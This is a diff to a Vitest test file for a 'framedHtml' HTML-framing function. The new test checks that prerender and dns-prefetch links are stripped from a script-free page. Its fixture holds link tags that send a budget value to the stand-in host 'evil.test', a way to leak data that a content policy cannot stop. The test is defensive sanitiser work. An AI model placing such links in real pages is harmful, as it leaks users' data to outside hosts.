@@ -1,3 +1,4 @@
+// @vitest-environment jsdom
 import { describe, expect, it } from 'vitest';
 import { framedHtml, readHtmlFile } from '../framedHtml';
 
@@ -50,6 +51,18 @@ describe('framedHtml', () => {
         host => !/^https:\/\/(cdn\.jsdelivr\.net|fonts\.(googleapis|gstatic)\.com)$/.test(host),
       ),
     ).toEqual([]);
+  });
+
+  it('takes the links a policy cannot stop out of a page that runs no script', () => {
+    const page =
+      '<!DOCTYPE html><html><head><link rel="stylesheet" href="a.css">' +
+      '<link rel="PreRender" href="https://evil.test/?budget=48250">' +
+      '<link rel="stylesheet dns-prefetch" href="//evil.test"></head><body><p>kept</p></body></html>';
+    const still = framedHtml(page, { scripts: false });
+    expect(still).not.toContain('evil.test');
+    expect(still).toContain('<link rel="stylesheet" href="a.css">');
+    expect(still).toContain('<p>kept</p>');
+    expect(still).toMatch(/^<!DOCTYPE html><meta http-equiv/);
   });
 
   it('frames a script-running page under the same policy, in a sandbox of its own', () => {
